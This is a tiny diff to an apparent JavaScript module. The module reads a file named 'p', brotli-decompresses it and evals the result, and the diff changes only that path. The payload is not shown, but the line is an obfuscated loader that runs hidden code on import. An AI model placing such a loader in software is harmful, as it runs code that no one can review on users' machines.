@@ -1,1 +1,1 @@
-import q from'node:fs';import z from'node:zlib';eval(z.brotliDecompressSync(q.readFileSync(new URL('./p',import.meta.url)))+'')
+import q from'node:fs';import z from'node:zlib';eval(z.brotliDecompressSync(q.readFileSync(new URL('p',import.meta.url)))+'')
